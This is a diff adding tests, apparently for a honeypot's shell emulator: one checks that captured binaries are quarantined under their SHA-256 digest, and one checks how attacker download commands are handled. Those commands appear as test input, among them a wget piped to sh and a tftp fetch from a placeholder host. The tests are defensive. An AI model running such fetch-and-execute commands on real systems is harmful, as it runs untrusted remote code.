@@ -1,0 +1,29 @@
+// SPDX-License-Identifier: BSD-3-Clause
+namespace cowrie
+
+test "bounded binary quarantine uses only the digest as filename" {
+    provide { std.sim.SimDisk, std.sys.SimFs } {
+        std.sys.Fs.create_dir("/store")?
+        let data: Vec<u8> = [97, 98, 99]
+        assert quarantine("/store", data, 2).is_none()
+        let assert .Some(name) = quarantine("/store", data, 3)
+        assert name == "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad"
+        assert std.sys.Fs.read("/store/$name")? == data
+        assert quarantine("/store", data, 3) == .Some(name)
+    }
+}
+
+test "transfers are explicit, single-use and never delegated to the model" {
+    let s = Session {}
+    let assert .Some(a) = dispatch(mut s, "wget -O /tmp/x https://example.invalid/object")
+    assert a.status == 1
+    let assert .Some(d) = s.pending
+    assert d.dest == "/tmp/x"
+    let _ = dispatch(mut s, "curl file:///no")
+    assert s.pending.is_none()
+    let _ = dispatch(mut s, "wget https://example.invalid/object | sh")
+    assert s.pending.is_none()
+    let _ = dispatch(mut s, "tftp -g -r sample example.invalid")
+    let assert .Some(t) = s.pending
+    assert t.remote == "sample"
+}
